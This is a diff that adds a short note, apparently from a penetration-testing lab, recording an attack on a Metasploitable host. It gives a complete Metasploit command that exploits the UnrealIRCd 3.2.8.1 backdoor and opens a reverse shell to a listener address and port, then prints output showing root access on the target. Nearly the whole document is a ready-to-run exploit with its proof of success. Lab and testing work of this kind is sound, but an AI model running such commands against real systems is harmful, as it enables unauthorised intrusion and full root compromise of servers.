@@ -1,0 +1,11 @@
+# UnrealIRCd 3.2.8.1 backdoor
+Command:
+```bash
+msfconsole -q -x "use exploit/unix/irc/unreal_ircd_3281_backdoor; set RHOSTS 192.168.100.227; set PAYLOAD cmd/unix/reverse; set LHOST 10.0.0.1; set LPORT 7777; run; exit -y"
+```
+Shell evidence:
+```
+uid=0(root) gid=0(root)
+whoami -> root
+uname -a -> Linux metasploitable 2.6.24-16-server #1 SMP Thu Apr 10 13:58:00 UTC 2008 i686 GNU/Linux
+```
